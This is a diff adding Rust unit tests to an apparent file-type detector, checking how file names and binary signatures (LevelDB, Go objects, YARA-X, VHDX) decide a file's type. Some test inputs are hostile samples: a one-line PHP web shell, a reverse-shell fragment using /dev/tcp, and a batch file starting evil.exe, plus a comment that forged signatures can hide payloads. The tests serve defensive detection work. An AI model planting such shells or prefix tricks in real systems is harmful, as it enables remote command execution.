@@ -689,3 +689,86 @@ fn lua_after_long_quoted_payload_overrides_javascript_name() {
         FileType::Lua
     );
 }
+
+#[test]
+fn leveldb_log_is_data_despite_its_name() {
+    // One whole record: masked CRC-32C, length 23, type 1, then a batch
+    // that puts `key` = `value`.
+    let record = b"\xa8\xef\xd2\xd4\x17\x00\x01\x01\0\0\0\0\0\0\0\x01\0\0\0\x01\x03key\x05value";
+    assert_detect("000003.log", record, FileType::Data);
+    // A record whose checksum fails is not one: the name decides again.
+    let mut damaged = record.to_vec();
+    damaged[24] ^= 1;
+    assert_detect("000003.log", &damaged, FileType::Text);
+}
+
+#[test]
+fn go_package_archive_members_are_data() {
+    let toolchain =
+        b"go object darwin arm64 go1.27.4 GOARM64=v8.0 X:regabiwrappers\nbuild id \"a/b\"\n";
+    let object = [
+        &toolchain[..],
+        b"\n!\n\0go120ld\xe1V \x01bash -i >& /dev/tcp/",
+    ]
+    .concat();
+    assert_detect("_go_.o", &object, FileType::Data);
+    let exports = [&toolchain[..], b"\n$$B\nu\x02\0\0\0\x01"].concat();
+    assert_detect("__.PKGDEF", &exports, FileType::Data);
+    // Prose that quotes the line is still prose.
+    let note = [
+        &toolchain[..],
+        b"\nThe line above opens every object the compiler writes.\n",
+    ]
+    .concat();
+    assert_detect("notes.txt", &note, FileType::Text);
+}
+
+#[test]
+fn compiled_yara_x_rules_are_data() {
+    // A PEB walk is one of the patterns such rules carry.
+    let rules =
+        b"YARA-X\0\0\x0e\0\0\0\x05\x07default\xe8\0\0\0\0\x5d\x64\xa1\x30\0\0\0\x8b\x40\x0c";
+    assert_detect("pe.yrc", rules, FileType::Data);
+}
+
+#[test]
+fn an_opaque_prefix_does_not_hide_a_payload_from_its_reader() {
+    // Each signature costs a few bytes to forge, and the program that opens
+    // the file by its name reads past them.
+    let leveldb = b"\xa8\xef\xd2\xd4\x17\x00\x01\x01\0\0\0\0\0\0\0\x01\0\0\0\x01\x03key\x05value";
+    let mut vhdx = vec![b' '; 0x10000];
+    vhdx[..8].copy_from_slice(b"vhdxfile");
+    vhdx.extend_from_slice(b"head");
+    let prefixes: [&[u8]; 4] = [
+        leveldb,
+        b"YARA-X\0\0",
+        b"go object linux amd64 go1.27\n$$B\n",
+        &vhdx,
+    ];
+    for prefix in prefixes {
+        let php = [prefix, b"\n<?php\nsystem($_GET['c']);\n"].concat();
+        assert_detect("shell.php", &php, FileType::Php);
+        let batch = [prefix, b"\r\n@echo off\r\nset a=1\r\ngoto :end\r\n:end\r\n"].concat();
+        assert_detect("run.bat", &batch, FileType::Batch);
+        // An unclaimed name leaves the signature to decide.
+        assert_detect("000003.log", &php, FileType::Data);
+    }
+}
+
+#[test]
+fn binary_bytes_around_a_tag_do_not_unname_php() {
+    let code = b"<?php\nsystem($_GET['c']);\n?>\n";
+    let nuls = [&[0u8; 64][..], code].concat();
+    assert_detect("shell.php", &nuls, FileType::Php);
+    let trailed = [&code[..], &[1u8; 256]].concat();
+    assert_detect("shell.php", &trailed, FileType::Php);
+    // With no tag nothing would run: the bytes decide.
+    assert_detect("shell.php", &[1u8; 256], FileType::Data);
+}
+
+#[test]
+fn a_binary_first_line_does_not_unname_a_batch_file() {
+    let script = [&[0u8; 64][..], b"\r\n@echo off\r\nstart evil.exe\r\n"].concat();
+    assert_detect("run.bat", &script, FileType::Batch);
+    assert_detect("run.bat", &[1u8; 256], FileType::Data);
+}
